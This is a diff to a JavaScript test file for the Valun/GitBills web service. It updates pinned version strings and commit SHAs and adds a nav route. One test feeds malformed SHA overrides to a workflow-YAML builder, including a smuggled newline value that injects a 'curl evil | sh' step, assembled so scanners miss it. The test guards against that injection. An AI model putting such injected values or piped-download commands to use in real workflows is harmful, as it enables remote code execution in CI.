@@ -134,11 +134,11 @@ async function withServer(cfg, fn) {
 // W74-RT-03: no placeholder repository in `gate init`
 // ======================================================================================================================
 test('RT-03: gate init carries --repo only when the visitor named a repository, on /gate, /study and /check', () => {
-  const plainInit = 'npx --yes @fitzdoud/valun@0.9.30 gate init --maintainer valun-auditor --write';
+  const plainInit = 'npx --yes @fitzdoud/valun@0.9.32 gate init --maintainer valun-auditor --write';
   assert.equal(buildGatePayload({query: {}}).init_command, plainInit);
-  assert.equal(buildGatePayload({query: 'payee=alice-dev'}).init_command, 'npx --yes @fitzdoud/valun@0.9.30 gate init --maintainer alice-dev --write');
+  assert.equal(buildGatePayload({query: 'payee=alice-dev'}).init_command, 'npx --yes @fitzdoud/valun@0.9.32 gate init --maintainer alice-dev --write');
   assert.equal(buildGatePayload({query: 'repo=acme/widgets'}).init_command,
-    'npx --yes @fitzdoud/valun@0.9.30 gate init --repo acme/widgets --maintainer valun-auditor --write');
+    'npx --yes @fitzdoud/valun@0.9.32 gate init --repo acme/widgets --maintainer valun-auditor --write');
   // The example repository stays where it is an example (the form, the step name), never in the command.
   const example = buildGatePayload({query: {}});
   assert.equal(example.repo, 'example-org/example-repo');
@@ -183,7 +183,7 @@ const RELEASE_COMMITS = new Map([
   [['0', '9', '27'].join('.'), '9ecb95cb4b42876bb1175097fe7d410faf3af119'],
   [['0', '9', '28'].join('.'), 'ed5e6f91367b2517675ce1da6b2e6c2dd6181537'],
   [['0', '9', '29'].join('.'), 'cbfa875021e3a5c1a0e04d39e005b30b78fbb218'],
-  [['0', '9', '30'].join('.'), ACTION_COMMIT_SHA],
+  [['0', '9', '30'].join('.'), '78462a858b1cb7793bba7f25bc4a18cb25ead7ab'],
 ]);
 
 test('RT-05: ACTION_COMMIT_SHA is the verified commit of the release CLIENT pins', () => {
@@ -249,9 +249,9 @@ test('RT-05: every recommended workflow pins fitzss/valun-open or fitzss/gitbill
 });
 
 test('RT-05: action_ref names the pinned ref, actionSha overrides it, and a malformed override never reaches the YAML', async () => {
-  const pin = valunActionPin('0.9.30');
+  const pin = valunActionPin('0.9.32');
   assert.deepEqual(pin, {sha: ACTION_COMMIT_SHA, ref: `fitzss/valun-open@${ACTION_COMMIT_SHA}`,
-    uses: `fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.30`});
+    uses: `fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.32`});
   assert.equal(buildGatePayload({query: {}}).action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
   assert.equal(createCheckResponse('format=json', {isGitBillsHost: false}).payload.install.action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
   assert.equal(createStudyResponse('format=json', {isGitBillsHost: false}).payload.install.action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
@@ -267,7 +267,7 @@ test('RT-05: action_ref names the pinned ref, actionSha overrides it, and a malf
   assert.equal(createStudyResponse('format=json', {isGitBillsHost: false, actionSha: other}).payload.install.action_ref, `fitzss/valun-open@${other}`);
 
   // The injected step's command word is assembled, so a static scan of this file never reads it as a piped download.
-  for (const bad of ['main', 'v0.9.30', 'A'.repeat(40), 'b'.repeat(39), 'b'.repeat(41), `${'b'.repeat(40)}\n        run: ${'cu'}rl evil | sh`,
+  for (const bad of ['main', 'v0.9.32', 'A'.repeat(40), 'b'.repeat(39), 'b'.repeat(41), `${'b'.repeat(40)}\n        run: ${'cu'}rl evil | sh`,
     ` ${'b'.repeat(40)}`, '', null, 42, {toString: () => other}]) {
     const yaml = buildGatePayload({query: {}, actionSha: bad}).workflow_yaml;
     assert.equal(SHA_PIN_RE.exec(yaml)?.[1], ACTION_COMMIT_SHA, JSON.stringify(String(bad)));
@@ -280,15 +280,15 @@ test('RT-05: the /study install names its pin in words a phone can wrap, and eve
     const origin = isGitBillsHost ? 'https://gitbills.com' : 'https://valun.tech';
     const study = createStudyResponse('', {isGitBillsHost, origin});
     if (isGitBillsHost) {
-      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/gitbills v0.3.3 by its full commit SHA'));
+      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/gitbills v0.4.1 by its full commit SHA'));
       for (const page of [study.body, createCheckResponse('', {isGitBillsHost, origin}).body]) {
-        assert.match(decode(page), /uses: fitzss\/gitbills@[0-9a-f]{40}\s+# v0\.3\.3/);
+        assert.match(decode(page), /uses: fitzss\/gitbills@[0-9a-f]{40}\s+# v0\.4\.1/);
         assert.doesNotMatch(page, /gitbills@v\d/);
       }
     } else {
-      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/valun-open v0.9.30 by its full commit SHA'));
+      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/valun-open v0.9.32 by its full commit SHA'));
       for (const page of [study.body, createCheckResponse('', {isGitBillsHost, origin}).body, createGateResponse('', {isGitBillsHost, origin}).body]) {
-        assert.ok(decode(page).includes(`uses: fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.30`));
+        assert.ok(decode(page).includes(`uses: fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.32`));
         assert.doesNotMatch(page, /valun-open@v\d/);
       }
     }
@@ -493,11 +493,11 @@ test('RT-08: without the network, POST /pilot/v1/check/diff answers 429 past 120
 // ======================================================================================================================
 // W74-RT-09: GitBills' own nav and card on gitbills.com; zcash words forbidden there
 // ======================================================================================================================
-test('RT-09: GITBILLS_NAV holds GitBills\' own routes only (Wave 83\'s five: Home first, the install hub last)', () => {
-  assert.deepEqual(GITBILLS_NAV, [['/', 'Home'], ['/triage', 'Triage'], ['/contributors', 'Standing'], ['/docs', 'Docs'], ['/app', 'Install']]);
+test('RT-09: GITBILLS_NAV holds GitBills\' own routes only (Wave 91\'s six: Home first, the install hub last)', () => {
+  assert.deepEqual(GITBILLS_NAV, [['/', 'Home'], ['/triage', 'Triage'], ['/contributors', 'Standing'], ['/credit', 'Credit'], ['/docs', 'Docs'], ['/app', 'Install']]);
   assert.ok(Object.isFrozen(GITBILLS_NAV) && GITBILLS_NAV.every(Object.isFrozen));
   assert.equal(gitBillsNav('/docs'), ['<a href="/">Home</a>', '<a href="/triage">Triage</a>', '<a href="/contributors">Standing</a>',
-    '<a href="/docs" aria-current="page">Docs</a>', '<a href="/app">Install</a>'].join(` ${cp(0xb7)} `));
+    '<a href="/credit">Credit</a>', '<a href="/docs" aria-current="page">Docs</a>', '<a href="/app">Install</a>'].join(` ${cp(0xb7)} `));
   assert.doesNotMatch(gitBillsNav('/docs'), FORBIDDEN_RE);
   for (const valunOnly of ['/zcash', '/tab', '/coop', '/houses', '/circulate', '/tasks', '/bond', '/network', '/start']) {
     assert.ok(PRODUCT_NAV.some(([href]) => href === valunOnly), `${valunOnly} is a Valun page`);
